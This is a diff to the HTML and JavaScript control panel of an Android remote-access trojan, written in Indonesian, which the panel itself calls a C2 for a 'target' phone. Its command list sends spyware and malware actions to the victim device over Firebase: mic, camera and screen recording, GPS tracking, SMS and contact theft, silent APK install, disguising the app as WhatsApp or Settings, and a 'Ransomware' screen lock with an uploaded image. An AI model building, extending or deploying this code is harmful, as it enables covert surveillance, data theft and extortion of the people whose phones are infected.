@@ -27,7 +27,6 @@
   .mono { font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; }
   .divider { height: 1px; background: rgba(255,230,235,0.07); }
   .dot-online { width: 8px; height: 8px; border-radius: 50%; background: #34D399; box-shadow: 0 0 10px rgba(52,211,153,0.7); }
-  .dot-offline { width: 8px; height: 8px; border-radius: 50%; background: #6B4A52; }
   .fade-in { animation: fadeIn 0.22s ease; }
   @keyframes fadeIn { from { opacity: 0; transform: translateY(6px); } to { opacity: 1; transform: translateY(0); } }
   .slide-up { animation: slideUp 0.24s cubic-bezier(0.2, 0.9, 0.3, 1); }
@@ -44,9 +43,44 @@
   .cat-chip.active { background: linear-gradient(135deg, #D62839, #9B1B30); color: #fff; border-color: transparent; }
   .console-line { font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; font-size: 11px; line-height: 1.55; }
   .nav-item.active { color: #E6394A; }
-  .nav-item.active .nav-indicator { background: #E6394A; }
   .badge-online { background: rgba(52,211,153,0.12); color: #34D399; border: 1px solid rgba(52,211,153,0.25); }
   .badge-offline { background: rgba(255,255,255,0.05); color: #8A6A71; border: 1px solid rgba(255,255,255,0.08); }
+  .picker-option {
+    display: flex; align-items: center; justify-content: space-between;
+    padding: 14px 18px; border-bottom: 1px solid rgba(255,230,235,0.08);
+    cursor: pointer; transition: background 0.15s;
+  }
+  .picker-option:last-child { border-bottom: none; }
+  .picker-option:active { background: rgba(214,40,57,0.15); }
+  .picker-option.selected { color: #E6394A; font-weight: 600; }
+  .picker-dot {
+    width: 18px; height: 18px; border-radius: 50%;
+    border: 2px solid rgba(255,230,235,0.3);
+    display: flex; align-items: center; justify-content: center;
+  }
+  .picker-option.selected .picker-dot { border-color: #E6394A; }
+  .picker-option.selected .picker-dot::after {
+    content: ''; width: 8px; height: 8px; border-radius: 50%; background: #E6394A;
+  }
+  .upload-box {
+    border: 1px dashed rgba(255,230,235,0.25);
+    border-radius: 16px; padding: 18px; text-align: center;
+    cursor: pointer; transition: all 0.15s;
+  }
+  .upload-box:active { background: rgba(214,40,57,0.1); border-color: #D62839; }
+  .upload-box.has-file { border-color: #34D399; background: rgba(52,211,153,0.08); }
+  .toast-bubble {
+    background: linear-gradient(135deg, #1F7A4D, #145C38);
+    color: #fff; padding: 10px 18px; border-radius: 24px;
+    font-size: 12px; font-weight: 600; box-shadow: 0 4px 16px rgba(0,0,0,0.4);
+  }
+  .stat-card {
+    background: rgba(58, 18, 27, 0.55);
+    border: 1px solid rgba(255, 230, 235, 0.08);
+    border-radius: 16px; padding: 12px; text-align: center;
+  }
+  .stat-value { font-size: 18px; font-weight: 700; color: #fff; line-height: 1.2; }
+  .stat-label { font-size: 10px; color: #9B737C; text-transform: uppercase; letter-spacing: 0.06em; margin-top: 2px; }
 </style>
 </head>
 <body class="min-h-screen bg-burgundy">
@@ -59,7 +93,7 @@
   </div>
 </div>
 
-<!-- ================= VIEW 1: DEVICES ================= -->
+<!-- ================= VIEW 1: DEVICE LIST ================= -->
 <div id="view-list" class="hidden min-h-screen pb-24">
   <header class="sticky top-0 z-30 bg-[#1A0A0E]/85 backdrop-blur-xl border-b border-white/5">
     <div class="px-5 pt-4 pb-3 flex items-center justify-between">
@@ -72,7 +106,6 @@
       </div>
     </div>
   </header>
-
   <main class="px-4 py-4 max-w-2xl mx-auto">
     <div class="flex items-center justify-between mb-3 px-1">
       <h2 class="text-[11px] font-semibold tracking-widest uppercase text-[#9B737C]">Device Terhubung</h2>
@@ -105,17 +138,17 @@
   <main class="px-4 py-4 max-w-2xl mx-auto">
     <!-- STATUS -->
     <div class="grid grid-cols-3 gap-2 mb-4">
-      <div class="surface rounded-2xl p-3 text-center">
-        <div class="text-[10px] text-[#9B737C] uppercase tracking-wider mb-1">Baterai</div>
-        <div id="st-battery" class="text-base font-bold text-white">—</div>
+      <div class="stat-card">
+        <div class="stat-value" id="st-battery">—</div>
+        <div class="stat-label">Baterai</div>
       </div>
-      <div class="surface rounded-2xl p-3 text-center">
-        <div class="text-[10px] text-[#9B737C] uppercase tracking-wider mb-1">Layar</div>
-        <div id="st-screen" class="text-base font-bold text-white">—</div>
+      <div class="stat-card">
+        <div class="stat-value" id="st-screen">—</div>
+        <div class="stat-label">Layar</div>
       </div>
-      <div class="surface rounded-2xl p-3 text-center">
-        <div class="text-[10px] text-[#9B737C] uppercase tracking-wider mb-1">Jaringan</div>
-        <div id="st-network" class="text-sm font-bold text-white">—</div>
+      <div class="stat-card">
+        <div class="stat-value" id="st-network">—</div>
+        <div class="stat-label">Jaringan</div>
       </div>
     </div>
 
@@ -133,7 +166,7 @@
     <!-- COMMAND GRID -->
     <div id="cmd-grid" class="grid grid-cols-2 gap-2.5 mb-5"></div>
 
-    <!-- MEDIA GALERI (foto / video hasil) -->
+    <!-- MEDIA GALERI -->
     <div class="mb-5">
       <div class="flex items-center justify-between mb-2 px-1">
         <h3 class="text-[11px] font-semibold tracking-widest uppercase text-[#9B737C]">Galeri Hasil</h3>
@@ -157,12 +190,27 @@
   </main>
 </div>
 
-<!-- ================= VIEW 3: PROFIL ================= -->
+<!-- ================= VIEW 3: AKTIVITAS ================= -->
+<div id="view-activity" class="hidden min-h-screen pb-24">
+  <header class="sticky top-0 z-30 bg-[#1A0A0E]/85 backdrop-blur-xl border-b border-white/5">
+    <div class="px-5 py-4">
+      <h1 class="text-lg font-bold text-white">Aktivitas</h1>
+      <p class="text-[11px] text-[#9B737C] mt-0.5">Log respon dari perangkat target</p>
+    </div>
+  </header>
+  <main class="px-4 py-4 max-w-2xl mx-auto">
+    <div id="activity-list" class="space-y-2">
+      <div class="text-center text-xs text-[#7A5A61] py-8">Belum ada aktivitas terekam</div>
+    </div>
+  </main>
+</div>
+
+<!-- ================= VIEW 4: PROFIL ================= -->
 <div id="view-profile" class="hidden min-h-screen pb-24">
   <header class="sticky top-0 z-30 bg-[#1A0A0E]/85 backdrop-blur-xl border-b border-white/5">
     <div class="px-5 py-4">
       <h1 class="text-lg font-bold text-white">Profil Operator</h1>
-      <p class="text-[11px] text-[#9B737C] mt-0.5">Konfigurasi C2 & Database</p>
+      <p class="text-[11px] text-[#9B737C] mt-0.5">Konfigurasi C2 dan Database</p>
     </div>
   </header>
   <main class="px-4 py-5 max-w-2xl mx-auto space-y-3">
@@ -179,10 +227,9 @@
         <div class="flex justify-between"><span class="text-[#9B737C]">Endpoint</span><span id="pf-url" class="font-mono text-white truncate max-w-[60%] text-right">—</span></div>
         <div class="flex justify-between"><span class="text-[#9B737C]">Auth Mode</span><span id="pf-auth" class="text-white">—</span></div>
         <div class="flex justify-between"><span class="text-[#9B737C]">Polling</span><span class="text-white">2 detik</span></div>
-        <div class="flex justify-between"><span class="text-[#9B737C]">Versi</span><span class="text-white">v3.0</span></div>
+        <div class="flex justify-between"><span class="text-[#9B737C]">Versi</span><span class="text-white">v4.0</span></div>
       </div>
     </div>
-
     <div class="surface rounded-2xl p-4">
       <div class="text-xs font-semibold text-white mb-2">Pengaturan Tampilan</div>
       <div class="space-y-2">
@@ -199,12 +246,12 @@
   </main>
 </div>
 
-<!-- ================= VIEW 4: CEK KONEKSI ================= -->
+<!-- ================= VIEW 5: CEK KONEKSI ================= -->
 <div id="view-conn" class="hidden min-h-screen pb-24">
   <header class="sticky top-0 z-30 bg-[#1A0A0E]/85 backdrop-blur-xl border-b border-white/5">
     <div class="px-5 py-4">
       <h1 class="text-lg font-bold text-white">Cek Koneksi</h1>
-      <p class="text-[11px] text-[#9B737C] mt-0.5">Monitoring realtime HP target & C2</p>
+      <p class="text-[11px] text-[#9B737C] mt-0.5">Monitoring realtime HP target dan C2</p>
     </div>
   </header>
   <main class="px-4 py-5 max-w-2xl mx-auto space-y-3">
@@ -230,28 +277,29 @@
   </main>
 </div>
 
-<!-- ================= BOTTOM NAV (3 TAB) ================= -->
+<!-- ================= BOTTOM NAV (4 TAB) ================= -->
 <nav class="fixed bottom-0 left-0 right-0 z-40 bg-[#140609]/95 backdrop-blur-xl border-t border-white/5">
-  <div class="max-w-2xl mx-auto grid grid-cols-3">
+  <div class="max-w-2xl mx-auto grid grid-cols-4">
     <button data-nav="list" class="nav-item active py-2.5 flex flex-col items-center relative text-[#8A6A71]">
-      <span class="nav-indicator absolute top-0 w-8 h-0.5 rounded-b bg-[#E6394A]"></span>
       <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="5" y="2" width="14" height="20" rx="2"/><line x1="12" y1="18" x2="12.01" y2="18"/></svg>
       <span class="text-[10px] font-medium mt-1">Device</span>
     </button>
+    <button data-nav="activity" class="nav-item py-2.5 flex flex-col items-center relative text-[#8A6A71]">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="22 12 18 12 15 21 9 3 6 12 2 12"/></svg>
+      <span class="text-[10px] font-medium mt-1">Aktivitas</span>
+    </button>
     <button data-nav="profile" class="nav-item py-2.5 flex flex-col items-center relative text-[#8A6A71]">
-      <span class="nav-indicator absolute top-0 w-0 h-0.5 rounded-b bg-[#E6394A]"></span>
       <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/><circle cx="12" cy="7" r="4"/></svg>
       <span class="text-[10px] font-medium mt-1">Profil</span>
     </button>
     <button data-nav="conn" class="nav-item py-2.5 flex flex-col items-center relative text-[#8A6A71]">
-      <span class="nav-indicator absolute top-0 w-0 h-0.5 rounded-b bg-[#E6394A]"></span>
       <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M5 12.55a11 11 0 0 1 14.08 0"/><path d="M1.42 9a16 16 0 0 1 21.16 0"/><path d="M8.53 16.11a6 6 0 0 1 6.95 0"/><line x1="12" y1="20" x2="12.01" y2="20"/></svg>
       <span class="text-[10px] font-medium mt-1">Cek Koneksi</span>
     </button>
   </div>
 </nav>
 
-<!-- ================= MODAL ================= -->
+<!-- ================= MODAL COMMAND ================= -->
 <div id="modal-backdrop" class="hidden fixed inset-0 z-50 flex items-end sm:items-center justify-center bg-black/75 backdrop-blur-sm">
   <div class="w-full max-w-md surface rounded-t-3xl sm:rounded-3xl slide-up max-h-[90vh] flex flex-col">
     <div class="px-5 py-4 border-b border-white/5">
@@ -266,8 +314,21 @@
   </div>
 </div>
 
-<!-- TOAST -->
-<div id="toast" class="fixed bottom-24 left-1/2 -translate-x-1/2 surface px-4 py-2 rounded-full text-xs hidden z-[60]"></div>
+<!-- ================= MODAL PICKER (custom select) ================= -->
+<div id="picker-backdrop" class="hidden fixed inset-0 z-[70] flex items-end justify-center bg-black/75 backdrop-blur-sm">
+  <div class="w-full max-w-md surface rounded-t-3xl slide-up">
+    <div class="px-5 py-4 border-b border-white/5 flex items-center justify-between">
+      <h3 id="picker-title" class="text-base font-semibold text-white">Pilih Menu</h3>
+      <button id="picker-close" class="text-xs text-[#9B737C]">Tutup</button>
+    </div>
+    <div id="picker-options" class="max-h-[60vh] overflow-y-auto scrollbar-thin"></div>
+  </div>
+</div>
+
+<!-- TOAST BUBBLE -->
+<div id="toast" class="fixed bottom-24 left-1/2 -translate-x-1/2 hidden z-[80]">
+  <div class="toast-bubble">Command executed</div>
+</div>
 
 <script>
 const CFG = window.C2_CONFIG;
@@ -278,10 +339,11 @@ let pollTimer = null;
 let activeCategory = 'all';
 let activeModal = null;
 let mediaItems = [];
+let activityItems = [];
+let activePicker = null;
 
-// ================= COMMAND REGISTRY (TANPA EMOJI) =================
+// ================= COMMAND REGISTRY =================
 const COMMANDS = [
-  // === AUDIO ===
   { id: 'tts', cat: 'audio', label: 'TTS', desc: 'Suarakan teks di HP target', cmd: '/tts', fields: [
     { key: 'text', label: 'Teks', type: 'text', placeholder: 'Halo apa kabar', required: true }
   ]},
@@ -291,8 +353,6 @@ const COMMANDS = [
   { id: 'voice', cat: 'audio', label: 'Rekam Mic', desc: 'Rekam suara dari mikrofon', cmd: '/voice', fields: [
     { key: 'sec', label: 'Durasi (detik)', type: 'number', min: 1, max: 60, default: 10, required: true }
   ]},
-
-  // === LAYAR ===
   { id: 'blank', cat: 'screen', label: 'Blank', desc: 'Layar kedip hitam putih', cmd: '/blank', fields: [
     { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
   ]},
@@ -309,30 +369,26 @@ const COMMANDS = [
   { id: 'chat', cat: 'screen', label: 'Chat Popup', desc: 'Tampilkan pesan di layar', cmd: '/chat', fields: [
     { key: 'text', label: 'Pesan', type: 'text', placeholder: 'Pesan admin', required: true }
   ]},
-
-  // === SPY ===
   { id: 'cam', cat: 'spy', label: 'Camera', desc: 'Foto depan dan belakang', cmd: '/cam', fields: [] },
   { id: 'ss', cat: 'spy', label: 'Screenshot', desc: 'Ambil screenshot layar', cmd: '/ss', fields: [] },
   { id: 'rec', cat: 'spy', label: 'Screen Record', desc: 'Rekam layar maks 30 detik', cmd: '/rec', fields: [
     { key: 'sec', label: 'Durasi (detik)', type: 'number', min: 1, max: 30, default: 10, required: true }
   ]},
   { id: 'location', cat: 'spy', label: 'Lokasi', desc: 'Lacak GPS start/stop', cmd: '/location', fields: [
-    { key: 'act', label: 'Aksi', type: 'select', options: [
-      { v: 'start', l: 'Start tracking' }, { v: 'stop', l: 'Stop tracking' }
+    { key: 'act', label: 'Pilih Menu', type: 'picker', options: [
+      { v: 'start', l: 'Mulai Lacak Lokasi' }, { v: 'stop', l: 'Hentikan Lacak Lokasi' }
     ], default: 'start', required: true }
   ]},
   { id: 'history', cat: 'spy', label: 'History', desc: 'Riwayat aplikasi dibuka', cmd: '/history', fields: [] },
   { id: 'sms', cat: 'spy', label: 'SMS', desc: 'Baca atau kirim SMS', cmd: '/sms', fields: [
-    { key: 'sub', label: 'Subcommand', type: 'select', options: [
-      { v: 'read', l: 'Baca' }, { v: 'send', l: 'Kirim' }
+    { key: 'sub', label: 'Pilih Menu', type: 'picker', options: [
+      { v: 'read', l: 'Baca SMS Terakhir' }, { v: 'send', l: 'Kirim SMS Baru' }
     ], default: 'read', required: true },
     { key: 'rest', label: 'Nomor dan teks (khusus Kirim)', type: 'text', placeholder: '08123xxx pesan', required: false }
   ]},
   { id: 'smsdump', cat: 'spy', label: 'SMS Dump', desc: 'Export semua SMS', cmd: '/smsdump', fields: [] },
   { id: 'calls', cat: 'spy', label: 'Call Log', desc: 'Riwayat panggilan', cmd: '/calls', fields: [] },
   { id: 'contacts', cat: 'spy', label: 'Kontak', desc: 'Dump kontak ke TXT dan PDF', cmd: '/contactsdump', fields: [] },
-
-  // === APLIKASI ===
   { id: 'apps', cat: 'app', label: 'List App', desc: 'Semua aplikasi terinstall', cmd: '/apps', fields: [] },
   { id: 'lock', cat: 'app', label: 'Lock App', desc: 'Blokir aplikasi', cmd: '/lock', fields: [
     { key: 'pkg', label: 'Package Name', type: 'text', placeholder: 'com.zhiliaoapp.musically', required: true }
@@ -350,31 +406,26 @@ const COMMANDS = [
   { id: 'install', cat: 'app', label: 'Install APK', desc: 'Download dan install APK', cmd: '/install', fields: [
     { key: 'url', label: 'URL APK', type: 'url', placeholder: 'https://...', required: true }
   ]},
-
-  // === SISTEM ===
   { id: 'info', cat: 'system', label: 'Info Device', desc: 'RAM, ROM, jaringan', cmd: '/info', fields: [] },
   { id: 'status', cat: 'system', label: 'Live Status', desc: 'Baterai, layar, jaringan', cmd: '/status', fields: [] },
   { id: 'wall', cat: 'system', label: 'Wallpaper', desc: 'Set wallpaper via URL', cmd: '/wall', fields: [
     { key: 'url', label: 'URL Gambar', type: 'url', placeholder: 'https://...', required: true }
   ]},
   { id: 'disguise', cat: 'system', label: 'Disguise', desc: 'Samarkan aplikasi', cmd: '/disguise', fields: [
-    { key: 'mode', label: 'Mode', type: 'select', options: [
+    { key: 'mode', label: 'Pilih Menu', type: 'picker', options: [
       { v: 'setting', l: 'Settings' }, { v: 'whatsapp', l: 'WhatsApp' },
       { v: 'telegram', l: 'Telegram' }, { v: 'custom', l: 'Custom' }, { v: 'none', l: 'Normal' }
     ], default: 'none', required: true }
   ]},
   { id: 'webapp', cat: 'system', label: 'Web-App Mode', desc: 'Aktifkan web-to-APK', cmd: '/webapp', fields: [
-    { key: 'act', label: 'Aksi', type: 'select', options: [
-      { v: 'on', l: 'ON' }, { v: 'off', l: 'OFF' }, { v: 'status', l: 'Status' }
+    { key: 'act', label: 'Pilih Menu', type: 'picker', options: [
+      { v: 'on', l: 'Aktifkan Mode Web' }, { v: 'off', l: 'Matikan Mode Web' }, { v: 'status', l: 'Cek Status' }
     ], default: 'status', required: true },
     { key: 'url', label: 'URL Web (jika ON)', type: 'url', placeholder: 'https://...', required: false }
   ]},
-
-  // === KUNCI ===
-  { id: 'ransom', cat: 'lock', label: 'Ransomware', desc: 'Kunci layar dengan password', cmd: '/ransom', upload: 'image', fields: [
-    { key: 'act', label: 'Aksi', type: 'select', options: [
-      { v: 'lock', l: 'Lock sekarang' }, { v: 'setpwd', l: 'Set password' },
-      { v: 'setmsg', l: 'Set pesan' }
+  { id: 'ransom', cat: 'lock', label: 'Ransomware', desc: 'Kunci layar dengan password', cmd: '/ransom', upload: 'image', uploadOnlyWhen: 'lock', fields: [
+    { key: 'act', label: 'Pilih Menu', type: 'picker', options: [
+      { v: 'lock', l: 'Lock Sekarang' }, { v: 'setpwd', l: 'Set Password' }, { v: 'setmsg', l: 'Set Pesan' }
     ], default: 'lock', required: true },
     { key: 'arg', label: 'Argumen (menit/password/teks)', type: 'text', placeholder: '1', required: false }
   ]},
@@ -419,10 +470,13 @@ async function fbPut(path, data) {
 }
 
 // ================= HELPERS =================
-function toast(msg, color = 'text-white') {
+function toast(msg, color = 'green') {
   const el = document.getElementById('toast');
-  el.textContent = msg;
-  el.className = 'fixed bottom-24 left-1/2 -translate-x-1/2 surface px-4 py-2 rounded-full text-xs z-[60] ' + color;
+  const bubble = el.querySelector('.toast-bubble');
+  bubble.textContent = msg;
+  if (color === 'green') bubble.style.background = 'linear-gradient(135deg, #1F7A4D, #145C38)';
+  else if (color === 'red') bubble.style.background = 'linear-gradient(135deg, #D62839, #9B1B30)';
+  else bubble.style.background = 'rgba(58,18,27,0.95)';
   el.classList.remove('hidden');
   clearTimeout(el._t);
   el._t = setTimeout(() => el.classList.add('hidden'), 2400);
@@ -441,27 +495,18 @@ function escapeHtml(s) {
 
 // ================= NAV =================
 function setNav(tab) {
-  document.querySelectorAll('.nav-item').forEach(b => {
-    b.classList.remove('active');
-    const ind = b.querySelector('.nav-indicator');
-    if (ind) ind.style.width = '0px';
-  });
+  document.querySelectorAll('.nav-item').forEach(b => b.classList.remove('active'));
   const active = document.querySelector('[data-nav="' + tab + '"]');
-  if (active) {
-    active.classList.add('active');
-    const ind = active.querySelector('.nav-indicator');
-    if (ind) ind.style.width = '32px';
-  }
-  document.getElementById('view-list').classList.add('hidden');
-  document.getElementById('view-control').classList.add('hidden');
-  document.getElementById('view-profile').classList.add('hidden');
-  document.getElementById('view-conn').classList.add('hidden');
+  if (active) active.classList.add('active');
+  ['view-list','view-control','view-activity','view-profile','view-conn'].forEach(id => {
+    document.getElementById(id).classList.add('hidden');
+  });
   if (tab === 'list') {
-    if (currentDeviceId) {
-      document.getElementById('view-control').classList.remove('hidden');
-    } else {
-      document.getElementById('view-list').classList.remove('hidden');
-    }
+    if (currentDeviceId) document.getElementById('view-control').classList.remove('hidden');
+    else document.getElementById('view-list').classList.remove('hidden');
+  } else if (tab === 'activity') {
+    document.getElementById('view-activity').classList.remove('hidden');
+    loadActivityTab();
   } else if (tab === 'profile') {
     document.getElementById('view-profile').classList.remove('hidden');
     fillProfile();
@@ -493,7 +538,7 @@ async function loadDevices() {
     }
     renderDeviceList();
   } catch (e) {
-    toast('Load gagal: ' + e.message, 'text-[#E6394A]');
+    toast('Load gagal: ' + e.message, 'red');
   }
 }
 function renderDeviceList() {
@@ -556,9 +601,11 @@ async function loadDeviceStatus() {
     if (!data) return;
     const info = data.info || {};
     document.getElementById('device-title').textContent = info.model || currentDeviceId;
-    document.getElementById('st-battery').textContent = data.status?.battery != null ? data.status.battery + '%' : '—';
-    document.getElementById('st-screen').textContent = data.status?.screen_on != null ? (data.status.screen_on ? 'ON' : 'OFF') : '—';
-    document.getElementById('st-network').textContent = data.status?.network || '—';
+    // STATUS - fix: pakai 0 sebagai fallback biar gak nampil "—"
+    const st = data.status || {};
+    document.getElementById('st-battery').textContent = st.battery != null ? st.battery + '%' : '0%';
+    document.getElementById('st-screen').textContent = st.screen_on != null ? (st.screen_on ? 'ON' : 'OFF') : '—';
+    document.getElementById('st-network').textContent = st.network || 'Offline';
 
     const results = data.results || {};
     for (const [cid, r] of Object.entries(results)) {
@@ -575,17 +622,11 @@ async function loadDeviceStatus() {
     consoleLines.sort((a, b) => (a.ts || 0) - (b.ts || 0));
     renderConsole();
 
-    // Media / hasil foto/video
     if (data.media) {
       const items = [];
-      for (const [k, v] of Object.entries(data.media)) {
-        items.push({ id: k, ...v });
-      }
+      for (const [k, v] of Object.entries(data.media)) items.push({ id: k, ...v });
       items.sort((a, b) => (b.ts || 0) - (a.ts || 0));
-      if (items.length !== mediaItems.length) {
-        mediaItems = items;
-        renderMedia();
-      }
+      if (items.length !== mediaItems.length) { mediaItems = items; renderMedia(); }
     }
   } catch (e) { console.error(e); }
 }
@@ -600,7 +641,7 @@ function renderMedia() {
   grid.innerHTML = '';
   mediaItems.slice(0, 12).forEach(m => {
     const wrap = document.createElement('div');
-    wrap.className = 'relative aspect-square rounded-xl overflow-hidden surface-light';
+    wrap.className = 'relative aspect-square rounded-xl overflow-hidden surface-light cursor-pointer';
     if (m.type === 'image' && m.data) {
       const img = document.createElement('img');
       img.src = m.data.startsWith('data:') ? m.data : 'data:image/jpeg;base64,' + m.data;
@@ -654,7 +695,7 @@ function renderCommandGrid() {
   const filtered = COMMANDS.filter(c => activeCategory === 'all' || c.cat === activeCategory);
   filtered.forEach(cmd => {
     const el = document.createElement('button');
-    el.className = 'cmd-btn btn-ghost rounded-2xl p-3 text-left';
+    el.className = 'btn-ghost rounded-2xl p-3 text-left';
     el.innerHTML = `
       <div class="text-sm font-semibold text-white">${cmd.label}</div>
       <div class="text-[10px] text-[#9B737C] mt-0.5 leading-snug">${cmd.desc}</div>
@@ -667,46 +708,51 @@ function renderCommandGrid() {
   }
 }
 
-// ================= MODAL =================
+// ================= MODAL COMMAND =================
 function openCommandModal(cmd) {
-  activeModal = { cmd };
+  activeModal = { cmd, file: null };
   document.getElementById('modal-title').textContent = cmd.label;
   document.getElementById('modal-desc').textContent = cmd.desc;
-
   const fields = document.getElementById('modal-fields');
   fields.innerHTML = '';
 
-  // === UPLOAD AREA ===
+  // === UPLOAD AREA (opsional untuk ransom, wajib untuk videolock) ===
   if (cmd.upload) {
     const box = document.createElement('div');
     box.className = 'mb-4';
     const accept = cmd.upload === 'video' ? 'video/*' : 'image/*';
-    const lbl = cmd.upload === 'video' ? 'Upload Video (maks 15MB)' : 'Upload Gambar (maks 5MB)';
+    const lbl = cmd.upload === 'video'
+      ? 'Upload Video (wajib, maks 15MB)'
+      : 'Upload Gambar (opsional, khusus Lock Sekarang)';
     box.innerHTML = `
       <label class="block text-xs text-[#9B737C] mb-1.5">${lbl}</label>
+      <div id="upload-box" class="upload-box">
+        <div id="upload-text" class="text-xs text-[#D9BFC4]">Tap untuk pilih file</div>
+        <div id="upload-file-name" class="text-[11px] text-[#34D399] mt-1.5 hidden"></div>
+      </div>
       <input type="file" id="upload-file" accept="${accept}" class="hidden">
-      <button type="button" id="upload-btn" class="w-full btn-ghost py-6 rounded-2xl text-xs text-[#D9BFC4] border-dashed">
-        Pilih file dari perangkat
-      </button>
-      <div id="upload-preview" class="mt-2 text-[11px] text-[#9B737C]"></div>
     `;
     fields.appendChild(box);
     setTimeout(() => {
-      const btn = document.getElementById('upload-btn');
+      const ubox = document.getElementById('upload-box');
       const inp = document.getElementById('upload-file');
-      const prev = document.getElementById('upload-preview');
-      btn.onclick = () => inp.click();
+      const fname = document.getElementById('upload-file-name');
+      const utext = document.getElementById('upload-text');
+      ubox.onclick = () => inp.click();
       inp.onchange = () => {
         const f = inp.files[0];
         if (!f) return;
         const maxMB = cmd.upload === 'video' ? 15 : 5;
         if (f.size > maxMB * 1024 * 1024) {
-          toast('File terlalu besar (maks ' + maxMB + 'MB)', 'text-[#E6394A]');
+          toast('File terlalu besar (maks ' + maxMB + 'MB)', 'red');
           inp.value = '';
           return;
         }
-        prev.textContent = 'Dipilih: ' + f.name + ' (' + (f.size / 1024).toFixed(0) + ' KB)';
         activeModal.file = f;
+        ubox.classList.add('has-file');
+        utext.classList.add('hidden');
+        fname.textContent = 'Dipilih: ' + f.name + ' (' + (f.size / 1024).toFixed(0) + ' KB)';
+        fname.classList.remove('hidden');
       };
     }, 10);
   }
@@ -722,18 +768,16 @@ function openCommandModal(cmd) {
       labelEl.textContent = f.label + (f.required ? ' *' : '');
       div.appendChild(labelEl);
 
-      if (f.type === 'select') {
-        const sel = document.createElement('select');
-        sel.id = 'field-' + f.key;
-        sel.className = 'w-full bg-white/5 border border-white/10 rounded-xl px-3 py-2.5 text-sm text-white';
-        f.options.forEach(o => {
-          const opt = document.createElement('option');
-          opt.value = o.v;
-          opt.textContent = o.l;
-          if (o.v === f.default) opt.selected = true;
-          sel.appendChild(opt);
-        });
-        div.appendChild(sel);
+      if (f.type === 'picker') {
+        const btn = document.createElement('button');
+        btn.type = 'button';
+        btn.id = 'field-' + f.key;
+        btn.className = 'w-full bg-white/5 border border-white/10 rounded-xl px-3 py-2.5 text-sm text-left text-white flex items-center justify-between';
+        btn.dataset.value = f.default || '';
+        const curLabel = f.options.find(o => o.v === (f.default || ''))?.l || 'Pilih...';
+        btn.innerHTML = `<span class="option-label">${curLabel}</span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round" class="text-[#9B737C]"><polyline points="6 9 12 15 18 9"/></svg>`;
+        btn.onclick = () => openPicker(f, btn);
+        div.appendChild(btn);
       } else {
         const inp = document.createElement('input');
         inp.id = 'field-' + f.key;
@@ -748,7 +792,6 @@ function openCommandModal(cmd) {
       fields.appendChild(div);
     });
   }
-
   document.getElementById('modal-backdrop').classList.remove('hidden');
 }
 function closeModal() {
@@ -756,6 +799,28 @@ function closeModal() {
   activeModal = null;
 }
 
+// ================= PICKER MODAL =================
+function openPicker(field, targetBtn) {
+  activePicker = { field, targetBtn };
+  document.getElementById('picker-title').textContent = field.label || 'Pilih Menu';
+  const opts = document.getElementById('picker-options');
+  opts.innerHTML = '';
+  field.options.forEach(o => {
+    const div = document.createElement('div');
+    div.className = 'picker-option' + (o.v === targetBtn.dataset.value ? ' selected' : '');
+    div.innerHTML = `<span>${o.l}</span><span class="picker-dot"></span>`;
+    div.onclick = () => {
+      targetBtn.dataset.value = o.v;
+      targetBtn.querySelector('.option-label').textContent = o.l;
+      document.getElementById('picker-backdrop').classList.add('hidden');
+      activePicker = null;
+    };
+    opts.appendChild(div);
+  });
+  document.getElementById('picker-backdrop').classList.remove('hidden');
+}
+
+// ================= FILE TO BASE64 =================
 function fileToBase64(file) {
   return new Promise((resolve, reject) => {
     const r = new FileReader();
@@ -765,6 +830,7 @@ function fileToBase64(file) {
   });
 }
 
+// ================= SEND COMMAND =================
 async function sendModalCommand() {
   if (!activeModal || !currentDeviceId) return;
   const { cmd } = activeModal;
@@ -772,41 +838,45 @@ async function sendModalCommand() {
 
   for (const f of cmd.fields) {
     const el = document.getElementById('field-' + f.key);
-    let val = el ? el.value.trim() : '';
+    let val;
+    if (f.type === 'picker') {
+      val = el ? el.dataset.value : '';
+    } else {
+      val = el ? el.value.trim() : '';
+    }
     if (f.required && !val) {
-      toast('Field "' + f.label + '" wajib diisi', 'text-[#E6394A]');
+      toast('Field "' + f.label + '" wajib diisi', 'red');
       return;
     }
     if (f.type === 'number' && val) {
       const n = Number(val);
-      if (isNaN(n)) { toast('Field "' + f.label + '" harus angka', 'text-[#E6394A]'); return; }
+      if (isNaN(n)) { toast('Field "' + f.label + '" harus angka', 'red'); return; }
       val = String(n);
     }
     if (val) parts.push(val);
   }
 
-  // === UPLOAD MEDIA ===
-  let uploadPath = null;
+  // Upload media
+  let uploadKey = null;
   if (cmd.upload) {
-    if (!activeModal.file) {
-      toast('Pilih file terlebih dahulu', 'text-[#E6394A]');
+    if (cmd.upload === 'video' && !activeModal.file) {
+      toast('Pilih video terlebih dahulu', 'red');
       return;
     }
-    try {
-      const b64 = await fileToBase64(activeModal.file);
-      if (cmd.upload === 'image') {
-        // Ransom background langsung pakai data URL base64 di SharedPref lewat command
-        const putRes = await fbPut('devices/' + currentDeviceId + '/ransom_bg', { data: b64, ts: Date.now() });
-        parts.push('__bg_upload__');
-        uploadPath = 'ransom_bg';
-      } else if (cmd.upload === 'video') {
-        const putRes = await fbPut('devices/' + currentDeviceId + '/videolock_upload', { data: b64, ts: Date.now() });
-        parts.push('__video_upload__');
-        uploadPath = 'videolock_upload';
+    if (activeModal.file) {
+      try {
+        const b64 = await fileToBase64(activeModal.file);
+        const fieldName = cmd.upload === 'video' ? 'videolock_upload' : 'ransom_bg_upload';
+        await fbPut('devices/' + currentDeviceId + '/' + fieldName, {
+          data: b64,
+          filename: activeModal.file.name,
+          ts: Date.now(),
+        });
+        uploadKey = fieldName;
+      } catch (e) {
+        toast('Upload gagal: ' + e.message, 'red');
+        return;
